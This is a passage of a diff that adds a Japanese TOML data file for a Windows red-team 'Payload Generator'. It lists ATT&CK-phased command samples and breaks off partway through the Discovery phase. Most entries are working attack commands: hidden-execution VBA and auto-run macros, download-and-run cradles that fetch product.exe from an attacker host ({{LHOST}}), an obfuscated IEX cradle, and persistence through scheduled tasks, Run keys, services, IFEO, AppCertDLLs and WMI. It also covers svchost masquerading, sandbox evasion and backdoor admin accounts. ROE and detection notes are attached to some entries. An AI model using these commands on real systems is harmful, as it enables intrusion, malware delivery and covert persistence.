@@ -1,0 +1,1690 @@
+# Payload Generator v0.4.0 — 表示payloadコマンド類（表示データ正本・実コマンド見本・Windows専用）
+# 正データ: src/data/payload-commands.toml（表示内容の編集元）
+# 参照データ: src/data/attack-catalog.json（技法ID・英語名・日本語名の照合元）
+# 収録: 18フェーズのうち見本あり15フェーズ（3〜17） / 107エントリ / 210見本
+# ビルド: python3 tools/package.py（dist/site/index.html を生成・検証）
+# 形式: TOML (Python 3.11+ tomllib で参照可・依存なし)
+# 技法の表示名は attack-catalog.json の名称を優先し、ja名はカタログから ID で参照する。
+# technique_name は attack-catalog.json の Enterprise 英語名と完全一致させる（ビルドで検証）。
+# ラベル接頭辞: 【高リスク】重大な影響・検知対象、【要管理者】管理者権限前提、【非推奨】旧式・高検知、【ROE必須】事前承認必須、
+#   【要確認】環境・バージョン・ツール依存で未確認。フェーズ17 Impactは注記のみでコマンド例を載せない。
+
+[meta]
+version = "0.4.0"
+source = "src/data/payload-commands.toml"
+tokens = ["LHOST", "LPORT", "RHOST", "RPORT", "USER", "PASS", "DOMAIN", "PID", "EXFIL"]
+
+[[phases]]
+n = 1
+en = "Reconnaissance"
+ja = "偵察"
+
+[[phases]]
+n = 2
+en = "Resource Development"
+ja = "資源準備"
+
+[[phases]]
+n = 3
+en = "Delivery"
+ja = "配信"
+
+[[phases]]
+n = 4
+en = "Social Engineering"
+ja = "誘導"
+
+[[phases]]
+n = 5
+en = "Exploitation"
+ja = "悪用"
+
+[[phases]]
+n = 6
+en = "Persistence"
+ja = "永続化"
+
+[[phases]]
+n = 7
+en = "Defense Evasion"
+ja = "防御回避"
+
+[[phases]]
+n = 8
+en = "Command & Control"
+ja = "遠隔操作"
+
+[[phases]]
+n = 9
+en = "Pivoting"
+ja = "踏み台"
+
+[[phases]]
+n = 10
+en = "Discovery"
+ja = "探索"
+
+[[phases]]
+n = 11
+en = "Privilege Escalation"
+ja = "権限昇格"
+
+[[phases]]
+n = 12
+en = "Execution"
+ja = "実行"
+
+[[phases]]
+n = 13
+en = "Credential Access"
+ja = "資格情報"
+
+[[phases]]
+n = 14
+en = "Lateral Movement"
+ja = "横展開"
+
+[[phases]]
+n = 15
+en = "Collection"
+ja = "収集"
+
+[[phases]]
+n = 16
+en = "Exfiltration"
+ja = "持ち出し"
+
+[[phases]]
+n = 17
+en = "Impact"
+ja = "影響"
+
+[[phases]]
+n = 18
+en = "Objectives"
+ja = "目的達成"
+
+[[entries]]
+phase = 3
+technique = "T1078.002"
+technique_name = "Domain Accounts"
+[[entries.samples]]
+type = "cmd"
+id = "03-01"
+label = "【高リスク】ドメイン資格情報で別プロセス起動"
+text = "runas /netonly /user:{{DOMAIN}}\\{{USER}} cmd.exe"
+[[entries.samples]]
+type = "note"
+id = "03-02"
+label = "ドメインアカウント利用の前提と統制"
+text = "ドメインアカウントは正規の認証情報を用いる手法で、脆弱性の悪用や総当たりは行わない。MFA・条件付きアクセス・ロックアウト閾値と監査ログの対象を確認し、ROEで許可されたアカウントと時間帯に限定して利用する。実行後はログオン時刻・送信元・アクセス先を記録する。"
+
+[[entries]]
+phase = 3
+technique = "T1078.003"
+technique_name = "Local Accounts"
+[[entries.samples]]
+type = "cmd"
+id = "03-03"
+label = "【要確認】ローカルアカウントでプロセス起動"
+text = "runas /user:%COMPUTERNAME%\\{{USER}} cmd.exe"
+[[entries.samples]]
+type = "note"
+id = "03-04"
+label = "ローカルアカウント利用の前提"
+text = "ローカルアカウントはLAPSや既定のAdministrator無効化、パスワードポリシーの設定を確認してから扱う。管理者権限が必要な操作は別途昇格し、監査ログ（4624等）でログオン種別と利用範囲を確認する。検証後は追加した権限やセッションを残さない。"
+
+[[entries]]
+phase = 3
+technique = "T1133"
+technique_name = "External Remote Services"
+[[entries.samples]]
+type = "cmd"
+id = "03-05"
+label = "公開RDPポートへ接続（要認証）"
+text = "mstsc /v:{{RHOST}}:{{RPORT}}"
+[[entries.samples]]
+type = "note"
+id = "03-06"
+label = "外部リモートサービス利用の前提"
+text = "VPN・RDP・RD Gateway・RD Web・公開SSHなど、境界から到達できる正規のリモートサービスを確認する。認証方式とMFA、アカウントのロックアウト、接続元IPの記録を確認し、許可された接続元と時間帯で検証する。認証情報は実値で記載しない。"
+
+[[entries]]
+phase = 3
+technique = "T1189"
+technique_name = "Drive-by Compromise"
+[[entries.samples]]
+type = "artifact"
+id = "03-07"
+label = "水飲み場型配信（既知脆弱性）"
+text = "侵害したWebサイトや広告経由でブラウザーの既知脆弱性を悪用する水飲み場型配信。対象ブラウザーのバージョン・パッチとサイト改ざんの検知観点を確認する。"
+
+[[entries]]
+phase = 3
+technique = "T1190"
+technique_name = "Exploit Public-Facing Application"
+[[entries.samples]]
+type = "cmd"
+id = "03-08"
+label = "公開Webアプリの応答ヘッダー確認"
+text = "curl.exe -skI https://{{RHOST}}:{{RPORT}}/"
+[[entries.samples]]
+type = "note"
+id = "03-09"
+label = "公開アプリ脆弱性検証の前提"
+text = "公開Webアプリの既知脆弱性は、対象URL・製品バージョン・パッチ状況とROEの許可範囲を確認してから検証する。Exploitコードは環境依存のため本データには含めない。検証は最小限のリクエストに留め、アクセスログとWAFの検知状況を確認する。"
+
+[[entries]]
+phase = 3
+technique = "T1566.001"
+technique_name = "Spearphishing Attachment"
+[[entries.samples]]
+type = "artifact"
+id = "03-10"
+label = "HTMLスマグリング添付"
+text = "HTMLにbase64化した成果物を埋め込み、開封時にJavaScriptでBlob化して保存・実行させる添付ファイル型の配信。"
+[[entries.samples]]
+type = "cmd"
+id = "03-11"
+label = "VBAマクロで非表示実行（.docm）"
+text = "VBA Shell \"cmd.exe /c %TEMP%\\product.exe\", vbHide"
+[[entries.samples]]
+type = "cmd"
+id = "03-12"
+label = "VBAマクロで非表示起動（.docm）"
+text = "VBA CreateObject(\"Wscript.Shell\").Run \"%TEMP%\\product.exe\", 0"
+[[entries.samples]]
+type = "cmd"
+id = "03-13"
+label = ".xlsm の自動実行マクロ"
+text = "Private Sub Workbook_Open()\n    Shell \"cmd.exe /c %TEMP%\\product.exe\", vbHide\nEnd Sub"
+[[entries.samples]]
+type = "artifact"
+id = "03-14"
+label = "【要確認】.isoコンテナ添付"
+text = "ISO内にproduct.exeを格納して添付し、マウント後に実行させる。ダウンロードしたISOへのMOTWはマウントで回避できる場合があるが、Windows更新で挙動が変わるため要検証。"
+[[entries.samples]]
+type = "artifact"
+id = "03-15"
+label = ".lnk 添付（リンク先設定）"
+text = "メール添付のproduct.lnkを開かせ、リンク先のcmd.exe /c %TEMP%\\product.exe を実行させる。表示名は正規文書に見せかける。"
+
+[[entries]]
+phase = 3
+technique = "T1566.002"
+technique_name = "Spearphishing Link"
+[[entries.samples]]
+type = "artifact"
+id = "03-16"
+label = "HTMLスマグリングへのリンク"
+text = "リンク先のHTMLページでbase64ペイロードをJavaScriptによりBlob化し、ブラウザーから保存させるURL誘導型の配信。メール添付ではなくリンクで届ける。"
+
+[[entries]]
+phase = 4
+technique = "T1204.001"
+technique_name = "Malicious Link"
+[[entries.samples]]
+type = "cmd"
+id = "04-01"
+label = "リンク先を既定ブラウザーで開く"
+text = "cmd.exe /c start \"\" \"http://{{LHOST}}:{{LPORT}}/index.html\""
+[[entries.samples]]
+type = "cmd"
+id = "04-02"
+label = "【非推奨】rundll32でURLを開く"
+text = "rundll32.exe url.dll,FileProtocolHandler http://{{LHOST}}:{{LPORT}}/page.hta"
+
+[[entries]]
+phase = 4
+technique = "T1204.002"
+technique_name = "Malicious File"
+[[entries.samples]]
+type = "cmd"
+id = "04-03"
+label = "【非推奨】mshtaでVBScriptを直接実行"
+text = "mshta vbscript:CreateObject(\"Wscript.Shell\").Run(\"cmd.exe /c %TEMP%\\product.exe\",0)(window.close)"
+[[entries.samples]]
+type = "artifact"
+id = "04-04"
+label = ".lnk 起動（リンク先設定）"
+text = "product.lnkのリンク先をcmd.exe /c %TEMP%\\product.exeに設定し、利用者がダブルクリックした際に実行させる。"
+[[entries.samples]]
+type = "note"
+id = "04-05"
+label = "ISOマウントから起動（手順）"
+text = "ISOをマウントし、ドライブレターを確認して格納されたproduct.exeを起動する。例: Mount-DiskImage -ImagePath C:\\Temp\\data.iso → Get-Volume でドライブ確認 → 該当ドライブのproduct.exeを実行。検証後はDismount-DiskImageで割り当て解除する。"
+
+[[entries]]
+phase = 5
+technique = "T1203"
+technique_name = "Exploitation for Client Execution"
+[[entries.samples]]
+type = "note"
+id = "05-01"
+label = "ブラウザーの既知脆弱性を悪用"
+text = "ブラウザー（Edge/Chrome等）の既知脆弱性を悪用するシナリオ。対象ブラウザーのバージョンとパッチ適用状況を確認し、検証環境でのみ実施する。Exploitコードはバージョン依存のため本データには含めない。"
+[[entries.samples]]
+type = "note"
+id = "05-02"
+label = "Officeの既知脆弱性を悪用"
+text = "Officeクライアント（Word/Excel等）の既知脆弱性を悪用するシナリオ。対象ビルドとパッチ適用状況を確認し、検証環境でのみ実施する。Exploitコードは環境・バージョン依存のため本データには含めない。"
+
+[[entries]]
+phase = 5
+technique = "T1210"
+technique_name = "Exploitation of Remote Services"
+[[entries.samples]]
+type = "note"
+id = "05-03"
+label = "SMB等リモートサービスの脆弱性"
+text = "SMB/NetBIOS/RDP等のリモートサービスの既知脆弱性を悪用するシナリオ。対象サービスの公開状況・パッチ・認証設定を確認し、許可された検証環境でのみ実施する。Exploitコードは本データには含めない。"
+
+[[entries]]
+phase = 6
+technique = "T1053.005"
+technique_name = "Scheduled Task"
+[[entries.samples]]
+type = "cmd"
+id = "06-01"
+label = "ログオン時に起動"
+text = "schtasks /create /tn ProductUpdateCheck /tr \"C:\\Windows\\Temp\\product.exe\" /sc onlogon /rl highest /f"
+[[entries.samples]]
+type = "cmd"
+id = "06-02"
+label = "毎日実行（日次）"
+text = "schtasks /create /tn ProdSync /tr \"C:\\Windows\\Temp\\product.exe\" /sc daily /st 09:00 /f"
+[[entries.samples]]
+type = "cmd"
+id = "06-03"
+label = "システム起動時に実行"
+text = "schtasks /create /tn ProdSync /tr \"C:\\Windows\\Temp\\product.exe\" /sc onstart /f"
+[[entries.samples]]
+type = "cmd"
+id = "06-04"
+label = "登録タスクを即時実行"
+text = "schtasks /run /tn ProductUpdateCheck"
+[[entries.samples]]
+type = "cmd"
+id = "06-05"
+label = "PowerShellでタスク登録"
+text = "powershell.exe -nop -c \"Register-ScheduledTask -TaskName ProductUpdateCheck -Action (New-ScheduledTaskAction -Execute 'C:\\Windows\\Temp\\product.exe') -Trigger (New-ScheduledTaskTrigger -AtLogOn) -RunLevel Highest\""
+
+[[entries]]
+phase = 6
+technique = "T1098"
+technique_name = "Account Manipulation"
+[[entries.samples]]
+type = "cmd"
+id = "06-06"
+label = "【高リスク】管理グループへユーザー追加"
+text = "net localgroup administrators backuser /add"
+
+[[entries]]
+phase = 6
+technique = "T1136.001"
+technique_name = "Local Account"
+[[entries.samples]]
+type = "cmd"
+id = "06-07"
+label = "【高リスク】ローカルユーザー追加（対話入力）"
+text = "net user backuser * /add"
+
+[[entries]]
+phase = 6
+technique = "T1505.003"
+technique_name = "Web Shell"
+[[entries.samples]]
+type = "note"
+id = "06-08"
+label = "【高リスク】Web Shell配置の前提と検知"
+text = "Web ShellはIIS/ASP.NET、PHP、Javaサーバーなど対象構成の実行権限と書き込み可能パスを確認し、ROEで許可された検証環境に限定する。ファイル名・ハッシュ・配置時刻と削除手順を事前に記録し、WebログとEDRの検知を確認する。検証後は作成したファイルと関連プロセスを残さず削除する。"
+[[entries.samples]]
+type = "cmd"
+id = "06-09"
+label = "【要確認】IISルートの新規スクリプト確認"
+text = "powershell.exe -nop -c \"Get-ChildItem C:\\inetpub\\wwwroot\\* -Recurse -Include *.aspx,*.asp,*.php,*.jsp | Sort-Object LastWriteTime -Descending | Select-Object -First 20 FullName,LastWriteTime\""
+
+[[entries]]
+phase = 6
+technique = "T1543.003"
+technique_name = "Windows Service"
+[[entries.samples]]
+type = "cmd"
+id = "06-10"
+label = "【高リスク】サービス新規作成（要管理者）"
+text = "sc create ProductSync binPath= \"C:\\Windows\\Temp\\product.exe\" start= auto"
+[[entries.samples]]
+type = "cmd"
+id = "06-11"
+label = "サービス開始"
+text = "sc start ProductSync"
+[[entries.samples]]
+type = "cmd"
+id = "06-12"
+label = "【高リスク】作成済みサービスの設定変更"
+text = "sc config ProductSync binPath= \"C:\\Windows\\Temp\\product.exe\""
+
+[[entries]]
+phase = 6
+technique = "T1546.003"
+technique_name = "Windows Management Instrumentation Event Subscription"
+[[entries.samples]]
+type = "note"
+id = "06-13"
+label = "【高リスク】WMIイベント永続化"
+text = "WMI永続化はroot\\subscriptionへ__EventFilter（トリガー）、CommandLineEventConsumer（実行）、__FilterToConsumerBinding（関連付け）を登録する。Windows PowerShell 5.1での例:\n$f = Set-WmiInstance -Namespace root\\subscription -Class __EventFilter -Arguments @{Name='ProductSync'; EventNamespace='root\\cimv2'; QueryLanguage='WQL'; Query=\"SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'\"}\n$c = Set-WmiInstance -Namespace root\\subscription -Class CommandLineEventConsumer -Arguments @{Name='ProductSync'; CommandLineTemplate='C:\\Windows\\Temp\\product.exe'}\nSet-WmiInstance -Namespace root\\subscription -Class __FilterToConsumerBinding -Arguments @{Filter=$f; Consumer=$c}\n検証後は同名のbinding・consumer・filterを削除する。Register-WmiEventは一時購読で再起動後に消えるため永続化には使えない。"
+
+[[entries]]
+phase = 6
+technique = "T1546.008"
+technique_name = "Accessibility Features"
+[[entries.samples]]
+type = "note"
+id = "06-14"
+label = "【高リスク】アクセシビリティ機能の差替え"
+text = "sethc.exe・utilman.exe・osk.exe・magnify.exe等のアクセシビリティ機能を、管理者権限でバックアップ後に差し替えるかIFEOでデバッガーを登録し、ログオン画面からの実行を検証する。誤設定で復旧が困難になるため、対象ホスト・時間帯・復元手順をROEで明記し、検証後は即時に元へ戻す。"
+[[entries.samples]]
+type = "cmd"
+id = "06-15"
+label = "utilmanのIFEO登録確認"
+text = "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\utilman.exe\""
+
+[[entries]]
+phase = 6
+technique = "T1546.009"
+technique_name = "AppCert DLLs"
+[[entries.samples]]
+type = "cmd"
+id = "06-16"
+label = "【高リスク】AppCertDLLsへDLL登録"
+text = "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\AppCertDLLs\" /v product /d \"C:\\Windows\\Temp\\product.dll\" /f"
+
+[[entries]]
+phase = 6
+technique = "T1546.012"
+technique_name = "Image File Execution Options Injection"
+[[entries.samples]]
+type = "cmd"
+id = "06-17"
+label = "【高リスク】IFEOでsethcにデバッガー登録"
+text = "reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe\" /v Debugger /d \"C:\\Windows\\Temp\\product.exe\" /f"
+
+[[entries]]
+phase = 6
+technique = "T1547.001"
+technique_name = "Registry Run Keys / Startup Folder"
+[[entries.samples]]
+type = "cmd"
+id = "06-18"
+label = "HKCU Run登録"
+text = "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v ProductSync /t REG_SZ /d \"C:\\Windows\\Temp\\product.exe\" /f"
+[[entries.samples]]
+type = "cmd"
+id = "06-19"
+label = "【高リスク】HKLM Runキー登録（要管理者）"
+text = "reg add \"HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v ProductSync /t REG_SZ /d \"C:\\Windows\\Temp\\product.exe\" /f"
+[[entries.samples]]
+type = "cmd"
+id = "06-20"
+label = "RunOnce登録"
+text = "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce\" /v ProductSync /t REG_SZ /d \"C:\\Windows\\Temp\\product.exe\" /f"
+[[entries.samples]]
+type = "cmd"
+id = "06-21"
+label = "スタートアップフォルダへ配置"
+text = "copy /y \"%TEMP%\\product.exe\" \"%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\\""
+
+[[entries]]
+phase = 6
+technique = "T1547.009"
+technique_name = "Shortcut Modification"
+[[entries.samples]]
+type = "note"
+id = "06-22"
+label = "既存.lnkのリンク先差し替え"
+text = "既存のショートカット（.lnk）のTargetPathを実行ファイルへ変更する。例: $s=New-Object -ComObject WScript.Shell; $l=$s.CreateShortcut('C:\\Users\\Public\\Desktop\\app.lnk'); $l.TargetPath='C:\\Windows\\Temp\\product.exe'; $l.Save()。利用者の起動時に実行されるため、検証後は元のTargetPathへ戻す。"
+
+[[entries]]
+phase = 7
+technique = "T1027"
+technique_name = "Obfuscated Files or Information"
+[[entries.samples]]
+type = "cmd"
+id = "07-01"
+label = "EncodedCommandで難読化実行（置換必須）"
+text = "powershell.exe -NoProfile -EncodedCommand <BASE64>"
+[[entries.samples]]
+type = "cmd"
+id = "07-02"
+label = "文字列連結でURLを難読化"
+text = "powershell.exe -nop -c \"IEX (New-Object Net.WebClient).DownloadString('h'+'ttp://{{LHOST}}:{{LPORT}}/task.ps1')\""
+[[entries.samples]]
+type = "note"
+id = "07-03"
+label = "環境変数による間接実行"
+text = "環境変数（%COMSPEC%、%windir%等）を展開して実行パスを難読化する。例: cmd.exe /c \"%COMSPEC%\" /c \"%TEMP%\\product.exe\"。検知では展開後のコマンドラインと親プロセスを確認する。"
+
+[[entries]]
+phase = 7
+technique = "T1036"
+technique_name = "Masquerading"
+[[entries.samples]]
+type = "cmd"
+id = "07-04"
+label = "日本語文書名へ変更"
+text = "cmd /c move /y \"%TEMP%\\product.exe\" \"%TEMP%\\文房具見本帳 製品確認記録票 第一版.exe\""
+[[entries.samples]]
+type = "cmd"
+id = "07-05"
+label = "正規プロセス名（svchost.exe）へ偽装"
+text = "cmd /c copy /y \"%TEMP%\\product.exe\" \"%TEMP%\\svchost.exe\""
+[[entries.samples]]
+type = "note"
+id = "07-06"
+label = "RTLOによる拡張子偽装"
+text = "ファイル名にU+202E（RLO）を使い、表示上の拡張子を偽装する。例: 表示名が文書に見えても実体は実行ファイルになる。解凍・表示環境による差異と検知観点を確認する。"
+[[entries.samples]]
+type = "note"
+id = "07-07"
+label = "二重拡張子による偽装"
+text = "product.pdf.exeのように二重拡張子を付け、拡張子を隠した環境で正規文書に見せかける。エクスプローラーの拡張子表示設定に依存するため、前提を確認する。"
+
+[[entries]]
+phase = 7
+technique = "T1140"
+technique_name = "Deobfuscate/Decode Files or Information"
+[[entries.samples]]
+type = "cmd"
+id = "07-08"
+label = "certutilでデコード"
+text = "certutil.exe -decode \"%TEMP%\\enc.txt\" \"%TEMP%\\out.bin\""
+[[entries.samples]]
+type = "cmd"
+id = "07-09"
+label = "PowerShellでbase64デコード実行（置換必須）"
+text = "powershell.exe -nop -c \"IEX([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('<BASE64>')))\""
+
+[[entries]]
+phase = 7
+technique = "T1497"
+technique_name = "Virtualization/Sandbox Evasion"
+[[entries.samples]]
+type = "cmd"
+id = "07-10"
+label = "VM判別で実行を抑止"
+text = "powershell.exe -nop -c \"if ((Get-CimInstance Win32_ComputerSystem).Manufacturer -match 'VMware|VirtualBox|innotek|QEMU|Xen') { exit } else { Start-Process ([IO.Path]::GetTempPath()+'product.exe') }\""
+[[entries.samples]]
+type = "cmd"
+id = "07-11"
+label = "BIOSベンダー取得（CIM）"
+text = "powershell.exe -nop -c \"Get-CimInstance Win32_BIOS | Select-Object -ExpandProperty Manufacturer\""
+
+[[entries]]
+phase = 7
+technique = "T1564"
+technique_name = "Hide Artifacts"
+[[entries.samples]]
+type = "cmd"
+id = "07-12"
+label = "隠し属性とシステム属性を付与"
+text = "attrib.exe +h +s \"%TEMP%\\product.exe\""
+[[entries.samples]]
+type = "cmd"
+id = "07-13"
+label = "非表示ウィンドウで実行"
+text = "powershell.exe -nop -w hidden -c \"Start-Process -FilePath ([IO.Path]::GetTempPath()+'product.exe') -WindowStyle Hidden\""
+
+[[entries]]
+phase = 7
+technique = "T1574.007"
+technique_name = "Path Interception by PATH Environment Variable"
+[[entries.samples]]
+type = "cmd"
+id = "07-14"
+label = "PATH環境変数の確認"
+text = "cmd /c echo %PATH%"
+[[entries.samples]]
+type = "note"
+id = "07-15"
+label = "書き込み可能PATHへの配置手順"
+text = "PATH上にユーザーが書き込めるディレクトリがある場合、そのディレクトリへ正規ツールと同名の実行ファイルを配置し、起動時に先に解決させる。例: C:\\Tools がPATHに含まれ正規のwhoami.exeより先に解決される場合、copy /y \"%TEMP%\\product.exe\" \"C:\\Tools\\whoami.exe\"。既定ではC:\\Windows\\TempはPATHに含まれない。検証後は配置ファイルを削除する。"
+
+[[entries]]
+phase = 8
+technique = "T1071.001"
+technique_name = "Web Protocols"
+[[entries.samples]]
+type = "artifact"
+id = "08-01"
+label = "HTTP/HTTPS C2ビーコン設定"
+text = "C2プロファイルでHTTP/HTTPSのURI・ヘッダー・User-Agent・スリープ間隔を正規通信に似せて設定する。検証では送信先と間隔、User-Agentの偽装を確認する。"
+
+[[entries]]
+phase = 8
+technique = "T1071.004"
+technique_name = "DNS"
+[[entries.samples]]
+type = "cmd"
+id = "08-02"
+label = "TXTレコードの解決確認"
+text = "powershell.exe -nop -c \"Resolve-DnsName -Name {{DOMAIN}} -Type TXT\""
+[[entries.samples]]
+type = "note"
+id = "08-03"
+label = "DNS経由C2の検証観点"
+text = "DNSのTXT・CNAME・NULLレコードなどにデータを埋め込むC2では、クエリ長・サブドメインのエントロピー・問い合わせ頻度が特徴になる。権限のある再帰DNSと検証ドメインを用意し、クエリログと外向き通信の許可状況を確認する。高頻度の問い合わせは検知されやすいため負荷を抑える。"
+
+[[entries]]
+phase = 8
+technique = "T1095"
+technique_name = "Non-Application Layer Protocol"
+[[entries.samples]]
+type = "cmd"
+id = "08-04"
+label = "ICMP到達性の確認"
+text = "ping -n 3 {{LHOST}}"
+[[entries.samples]]
+type = "note"
+id = "08-05"
+label = "非アプリケーション層のC2前提"
+text = "ICMP・RAWソケット・独自TCP/UDPペイロードなど非アプリケーション層の通信は、境界ファイアウォールとプロキシの通過可否、EDRのネットワーク検知、宛先制限を確認してから検証する。専用インプラントがないと再現できないため、本データではコマンドを限定し、許可された宛先にのみ送信する。"
+
+[[entries]]
+phase = 8
+technique = "T1102"
+technique_name = "Web Service"
+[[entries.samples]]
+type = "cmd"
+id = "08-06"
+label = "WebサービスへのHTTPS疎通確認"
+text = "curl.exe -sS -I https://{{LHOST}}/"
+[[entries.samples]]
+type = "note"
+id = "08-07"
+label = "正規Webサービス濫用の検証前提"
+text = "GitHub・Paste・クラウドストレージ・メッセージングAPI等の正規WebサービスをC2や受け渡しに使う場合、組織の許可済みサービスとテナントを確認する。認証トークンは実データを置かず、アクセスログ・API利用制限・DLPの検知を確認する。検証後は作成したリポジトリやファイルを削除する。"
+
+[[entries]]
+phase = 8
+technique = "T1105"
+technique_name = "Ingress Tool Transfer"
+[[entries.samples]]
+type = "cmd"
+id = "08-08"
+label = "【非推奨】certutilでダウンロード"
+text = "certutil.exe -urlcache -split -f http://{{LHOST}}:{{LPORT}}/product.exe %TEMP%\\product.exe"
+[[entries.samples]]
+type = "cmd"
+id = "08-09"
+label = "【非推奨】bitsadminでダウンロード"
+text = "bitsadmin /transfer sync /download /priority high http://{{LHOST}}:{{LPORT}}/product.exe C:\\Windows\\Temp\\product.exe"
+[[entries.samples]]
+type = "cmd"
+id = "08-10"
+label = "curl.exeでダウンロード"
+text = "curl.exe -sSL -o %TEMP%\\product.exe http://{{LHOST}}:{{LPORT}}/product.exe"
+[[entries.samples]]
+type = "cmd"
+id = "08-11"
+label = "IWRでダウンロード"
+text = "powershell.exe -NoProfile -c \"Invoke-WebRequest http://{{LHOST}}:{{LPORT}}/product.exe -OutFile ([IO.Path]::GetTempPath()+'product.exe')\""
+[[entries.samples]]
+type = "cmd"
+id = "08-12"
+label = "WebClientでダウンロード"
+text = "powershell.exe -nop -c \"(New-Object Net.WebClient).DownloadFile('http://{{LHOST}}:{{LPORT}}/product.exe',[IO.Path]::GetTempPath()+'product.exe')\""
+[[entries.samples]]
+type = "cmd"
+id = "08-13"
+label = "Start-BitsTransferでダウンロード"
+text = "powershell.exe -nop -c \"Start-BitsTransfer -Source http://{{LHOST}}:{{LPORT}}/product.exe -Destination C:\\Windows\\Temp\\product.exe\""
+[[entries.samples]]
+type = "cmd"
+id = "08-14"
+label = "TLS1.2強制＋HTTPSダウンロード"
+text = "powershell.exe -nop -c \"[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; Invoke-WebRequest -UseBasicParsing https://{{LHOST}}:{{LPORT}}/product.exe -OutFile \\\"$env:TEMP\\product.exe\\\"\""
+
+[[entries]]
+phase = 8
+technique = "T1132"
+technique_name = "Data Encoding"
+[[entries.samples]]
+type = "artifact"
+id = "08-15"
+label = "C2通信のbase64符号化"
+text = "C2チャネルの送受信データをbase64で符号化し、平文のコマンドや成果物がログに残るのを避ける設定。復号手順と検知時のデコード観点を確認する。"
+
+[[entries]]
+phase = 8
+technique = "T1219"
+technique_name = "Remote Access Tools"
+[[entries.samples]]
+type = "note"
+id = "08-16"
+label = "【高リスク】リモート管理ツール利用の前提"
+text = "AnyDesk・TeamViewer・ScreenConnect・RMM等の正規リモート管理ツールは、導入済みソフトウェアとライセンス、認証設定、監査ログの有無を確認する。無断導入は検知・遮断対象となるため、ROEで許可された検証端末に限定し、検証後はアンインストールと設定の復元を行う。"
+[[entries.samples]]
+type = "cmd"
+id = "08-17"
+label = "【要確認】常駐リモート管理ツールの確認"
+text = "powershell.exe -nop -c \"Get-Service | Where-Object { $_.Name -match 'AnyDesk|TeamViewer|ScreenConnect' } | Select-Object Name,Status\""
+
+[[entries]]
+phase = 8
+technique = "T1571"
+technique_name = "Non-Standard Port"
+[[entries.samples]]
+type = "artifact"
+id = "08-18"
+label = "非標準ポートでのC2待受"
+text = "C2リスナーを443/80等以外のポート（例: 8080/8443）で待ち受け、ファイアウォールの許可状況と検知ルールの対象外かを確認する設定。"
+
+[[entries]]
+phase = 8
+technique = "T1573"
+technique_name = "Encrypted Channel"
+[[entries.samples]]
+type = "artifact"
+id = "08-19"
+label = "HTTPS/暗号化C2設定"
+text = "TLS証明書と暗号スイートを設定し、ビーコン通信をHTTPSで暗号化する。自己署名証明書の検証無効化などクライアント設定と検知観点を確認する。"
+
+[[entries]]
+phase = 9
+technique = "T1090"
+technique_name = "Proxy"
+[[entries.samples]]
+type = "artifact"
+id = "09-01"
+label = "SOCKSプロキシ／ポートフォワード"
+text = "C2ピボット用のSOCKSプロキシ（例: ローカル待受1080番から内部ネットワークへ転送）を設定する。待受ポート・認証・転送経路を記録し、検証後は停止する。"
+
+[[entries]]
+phase = 9
+technique = "T1572"
+technique_name = "Protocol Tunneling"
+[[entries.samples]]
+type = "cmd"
+id = "09-02"
+label = "SSHローカルポートフォワード"
+text = "ssh.exe -N -L 8080:127.0.0.1:80 {{USER}}@{{RHOST}}"
+[[entries.samples]]
+type = "note"
+id = "09-03"
+label = "【要確認】トンネリング手段の選定と前提"
+text = "SSH・Chisel・DNS・ICMPなどによるトンネリングは、利用可能なアウトバウンドポートとプロキシ、宛先制限、検知ルールを確認する。踏み台ホストの管理者権限と中継先への到達性が前提で、許可された経路と時間帯に限定する。検証後はトンネルと関連プロセスを停止する。"
+
+[[entries]]
+phase = 10
+technique = "T1012"
+technique_name = "Query Registry"
+[[entries.samples]]
+type = "cmd"
+id = "10-01"
+label = "Runキーをreg queryで確認"
+text = "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\""
+
+[[entries]]
+phase = 10
+technique = "T1018"
+technique_name = "Remote System Discovery"
+[[entries.samples]]
+type = "cmd"
+id = "10-02"
+label = "近隣ホストをGet-NetNeighborで列挙"
+text = "powershell.exe -nop -c \"Get-NetNeighbor -AddressFamily IPv4 | Select-Object IPAddress,LinkLayerAddress,State\""
+[[entries.samples]]
+type = "note"
+id = "10-03"
+label = "リモートシステム探索の観点"
+text = "ARP/NDテーブル、DNS、ADのコンピューターオブジェクト、管理共有の応答から到達可能なホストを整理する。広範囲のスキャンはIDS/IPSで検知されるため、許可されたセグメントとレートに限定し、探索結果と実行時刻を記録する。"
+
+[[entries]]
+phase = 10
+technique = "T1033"
+technique_name = "System Owner/User Discovery"
+[[entries.samples]]
+type = "cmd"
+id = "10-04"
+label = "whoamiで現在のユーザーと特権確認"
+text = "whoami /all"
+[[entries.samples]]
+type = "cmd"
+id = "10-05"
+label = "ログオン中ユーザーの一覧"
+text = "query user"
+
+[[entries]]
+phase = 10
+technique = "T1049"
+technique_name = "System Network Connections Discovery"
+[[entries.samples]]
+type = "cmd"
+id = "10-06"
+label = "netstatで接続一覧"
+text = "netstat -an"
+[[entries.samples]]
+type = "cmd"
+id = "10-07"
+label = "Get-NetTCPConnectionで接続確認"
+text = "powershell.exe -nop -c \"Get-NetTCPConnection | Where-Object State -eq 'Established' | Select-Object LocalAddress,LocalPort,RemoteAddress,RemotePort\""
+[[entries.samples]]
+type = "cmd"
+id = "10-08"
+label = "arpでARPテーブル確認"
+text = "arp -a"
+
+[[entries]]
+phase = 10
+technique = "T1057"
+technique_name = "Process Discovery"
+[[entries.samples]]
+type = "cmd"
+id = "10-09"
+label = "tasklistでプロセス一覧"
+text = "tasklist"
+[[entries.samples]]
+type = "cmd"
+id = "10-10"
+label = "Get-Processでプロセス一覧"
+text = "powershell.exe -nop -c \"Get-Process | Select-Object Name,Id\""
+
+[[entries]]
+phase = 10
+technique = "T1069.002"
+technique_name = "Domain Groups"
+[[entries.samples]]
+type = "cmd"
+id = "10-11"
+label = "ドメイングループ一覧"
